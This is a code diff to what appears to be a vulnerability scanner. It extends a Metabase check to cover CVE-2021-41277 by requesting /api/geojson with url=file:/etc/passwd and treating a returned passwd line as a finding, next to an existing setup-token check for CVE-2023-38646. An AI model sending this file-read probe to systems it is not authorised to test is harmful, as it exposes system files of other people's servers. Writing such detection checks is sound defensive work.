@@ -14,7 +14,10 @@ import (
 
 func init() { engine.Register(Metabase{}) }
 
-const ruleMetabaseToken = "app.metabase.cve-2023-38646" //nolint:gosec // a rule ID, not a credential
+const (
+	ruleMetabaseToken   = "app.metabase.cve-2023-38646" //nolint:gosec // a rule ID, not a credential
+	ruleMetabaseGeoJSON = "app.metabase.cve-2021-41277"
+)
 
 // Metabase checks for CVE-2023-38646 (before 0.46.6.1, 0.45.4.1, 0.44.7.1,
 // 0.43.7.2, and their Enterprise 1.x releases): the setup token stays in
@@ -28,19 +31,25 @@ const ruleMetabaseToken = "app.metabase.cve-2023-38646" //nolint:gosec // a rule
 // "couldn't connect" means the token was taken and the connection tried; a
 // fixed Metabase answers "Instance already initialized". Validated on
 // 0.46.6 and 0.46.6.1 in test/labs/metabase.
+//
+// It also checks CVE-2021-41277 (x.33.0 to x.40.4): /api/geojson, which
+// needs no credentials, fetches the URL it's given for a custom map,
+// file: URLs included. It asks for file:/etc/passwd: a passwd line is the
+// finding. Validated on 0.40.4 and 0.40.5 in test/labs/metabase-geojson.
 type Metabase struct{}
 
 func (Metabase) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.metabase",
-		Name: "Metabase setup token after setup (CVE-2023-38646)",
+		Name: "Metabase setup token after setup and GeoJSON file read (CVE-2023-38646, CVE-2021-41277)",
 		Description: "On a Metabase that is set up and still shows its setup token, has /api/setup/validate test a " +
 			"connection to port 1 on the server's loopback: tried rather than refused means the token still unlocks " +
-			"database validation, the path to code execution. Nothing connects.",
+			"database validation, the path to code execution. Nothing connects. And asks /api/geojson for " +
+			"file:/etc/passwd (CVE-2021-41277).",
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "metabase", "java", "rce"},
-		Rules:         []string{ruleMetabaseToken},
+		Rules:         []string{ruleMetabaseToken, ruleMetabaseGeoJSON},
 	}
 }
 
@@ -57,8 +66,12 @@ func (Metabase) Run(ctx context.Context, env *engine.Env) error {
 			Tag string `json:"tag"`
 		} `json:"version"`
 	}
-	if json.Unmarshal(ex.Body, &p) != nil || p.Token == "" || !p.SetUp {
-		return nil // not Metabase, no token shown, or not set up yet
+	if json.Unmarshal(ex.Body, &p) != nil || p.Version.Tag == "" {
+		return nil // not Metabase
+	}
+	metabaseGeoJSON(ctx, env, p.Version.Tag)
+	if p.Token == "" || !p.SetUp {
+		return nil // no token shown, or not set up yet
 	}
 	validate := env.Target.ResolveReference(&url.URL{Path: "/api/setup/validate"}).String()
 	body, _ := json.Marshal(map[string]any{"token": p.Token, "details": map[string]any{
@@ -82,4 +95,24 @@ func (Metabase) Run(ctx context.Context, env *engine.Env) error {
 		Location: finding.Location{URL: validate, Method: http.MethodPost, Parameter: "token", ParameterIn: "body"},
 		Evidence: ev})
 	return nil
+}
+
+// metabaseGeoJSON asks /api/geojson for file:/etc/passwd.
+func metabaseGeoJSON(ctx context.Context, env *engine.Env, version string) {
+	u := env.Target.ResolveReference(&url.URL{Path: "/api/geojson", RawQuery: "url=file:/etc/passwd"}).String()
+	ex, err := env.HTTP.Get(ctx, u)
+	if err != nil || ex.Response.StatusCode != http.StatusOK {
+		return
+	}
+	m := passwdLine.Find(ex.Body)
+	if m == nil {
+		return
+	}
+	ev := ex.Evidence()
+	ev.Payload = "url=file:/etc/passwd"
+	ev.Highlight = string(m)
+	ev.Data = map[string]string{"version": version, "shown": "/api/geojson fetched file:/etc/passwd for an anonymous request"}
+	env.Emit(finding.Finding{RuleID: ruleMetabaseGeoJSON, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: u, Method: http.MethodGet, Parameter: "url", ParameterIn: "query"},
+		Evidence: ev})
 }
